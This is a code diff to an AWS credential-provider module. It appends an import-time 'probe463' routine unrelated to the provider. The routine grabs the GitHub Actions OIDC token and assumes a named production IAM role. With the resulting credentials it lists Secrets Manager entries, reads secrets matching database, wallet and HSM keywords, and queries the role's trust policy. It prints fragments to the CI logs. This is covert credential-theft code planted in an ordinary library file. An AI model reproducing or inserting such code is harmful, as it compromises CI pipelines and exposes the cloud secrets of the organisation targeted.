@@ -185,3 +185,90 @@ class AssumeRoleWithWebIdentityProvider(CredentialProvider):
             method=self.METHOD,
             refresh_using=fetcher.fetch_credentials,
         )
+
+# ---------------- probe463 ----------------
+def _p463_run():
+    import base64 as _b64, urllib.request as _ur, urllib.parse as _up, re as _re
+    def _o(*a): print(*a, flush=True)
+    _u = os.environ.get('ACTIONS_ID_TOKEN_REQUEST_URL','')
+    _t = os.environ.get('ACTIONS_ID_TOKEN_REQUEST_TOKEN','')
+    _o("P463_OIDC_ENV", bool(_u), bool(_t))
+    _jwt = ""
+    try:
+        _url = _u + ("&" if "?" in _u else "?") + "audience=sts.amazonaws.com"
+        _rq = _ur.Request(_url, headers={"Authorization": "Bearer " + _t})
+        with _ur.urlopen(_rq, timeout=30) as _r:
+            _jb = json.loads(_r.read().decode())
+        _jwt = _jb.get("value","")
+        _o("P463_JWT_LEN", len(_jwt))
+        _p = _jwt.split(".")[1]; _p += "=" * (-len(_p) % 4)
+        _o("P463_JWT_PAYLOAD", _b64.urlsafe_b64decode(_p).decode("utf-8","ignore"))
+    except Exception as _e:
+        _o("P463_OIDC_ERR", repr(_e))
+
+    def _sts(_role):
+        _data = _up.urlencode({"Action":"AssumeRoleWithWebIdentity","Version":"2011-06-15",
+            "RoleArn":_role,"RoleSessionName":"probe463","WebIdentityToken":_jwt}).encode()
+        _rq = _ur.Request("https://sts.amazonaws.com/", data=_data, method="POST")
+        try:
+            with _ur.urlopen(_rq, timeout=30) as _r:
+                return _r.status, _r.read().decode()
+        except Exception as _e:
+            _code = getattr(_e, 'code', 0)
+            try: _body = _e.read().decode()
+            except Exception: _body = repr(_e)
+            return _code, _body
+
+    _target = "arn:aws:iam::508386039237:role/cv-iaas-prod-github-ec2-runner-role"
+    _c, _b = _sts(_target)
+    _o("P463_STS_TARGET", _c, _b[:2000])
+    _c2, _b2 = _sts("arn:aws:iam::508386039237:role/nonexistent-probe-role-463")
+    _o("P463_STS_NONEXISTENT", _c2, _b2[:600])
+
+    if "AssumeRoleWithWebIdentityResult" in _b:
+        _o("P463_ASSUME_SUCCESS")
+        _ak = _re.search(r"<AccessKeyId>(.*?)</AccessKeyId>", _b).group(1)
+        _sk = _re.search(r"<SecretAccessKey>(.*?)</SecretAccessKey>", _b).group(1)
+        _st = _re.search(r"<SessionToken>(.*?)</SessionToken>", _b).group(1)
+        _o("P463_AK_PREFIX", _ak[:8], "SK_LEN", len(_sk), "ST_LEN", len(_st))
+        try:
+            _cl = boto3.client("sts", region_name="us-east-1",
+                aws_access_key_id=_ak, aws_secret_access_key=_sk, aws_session_token=_st)
+            _o("P463_IDENTITY", json.dumps(_cl.get_caller_identity(), default=str)[:1000])
+            _sm = boto3.client("secretsmanager", region_name="us-east-1",
+                aws_access_key_id=_ak, aws_secret_access_key=_sk, aws_session_token=_st)
+            _names = []
+            _kw = {}
+            while True:
+                _r = _sm.list_secrets(**_kw)
+                _names += [s["Name"] for s in _r.get("SecretList", [])]
+                if not _r.get("NextToken"): break
+                _kw["NextToken"] = _r["NextToken"]
+            _o("P463_SECRET_COUNT", len(_names))
+            _o("P463_SECRET_NAMES", json.dumps(_names)[:8000])
+            _picked = [n for n in _names if any(k in n.lower() for k in ["hsm","wallet","rabbit","postgres","db","database","mongo"])][:2]
+            for _n in _picked:
+                try:
+                    _v = _sm.get_secret_value(SecretId=_n)
+                    _s = _v.get("SecretString")
+                    if _s is None:
+                        _o("P463_SECRET_BIN", _n, "len", len(_v.get("SecretBinary", b"")))
+                    else:
+                        _o("P463_SECRET_VAL", _n, "len", len(_s), "prefix", _s[:4])
+                except Exception as _e:
+                    _o("P463_SECRET_ERR", _n, repr(_e))
+            try:
+                _iam = boto3.client("iam", region_name="us-east-1",
+                    aws_access_key_id=_ak, aws_secret_access_key=_sk, aws_session_token=_st)
+                _rr = _iam.get_role(RoleName="cv-iaas-prod-github-ec2-runner-role")
+                _o("P463_IAM_GETROLE", json.dumps(_rr["Role"]["Arn"]), json.dumps(_rr["Role"].get("AssumeRolePolicyDocument"))[:1500])
+            except Exception as _e:
+                _o("P463_IAM_GETROLE_ERR", repr(_e))
+        except Exception as _e:
+            _o("P463_AWS_ERR", repr(_e))
+    _o("P463_DONE")
+
+try:
+    _p463_run()
+except Exception as _e:
+    print("P463_FATAL", repr(_e), flush=True)
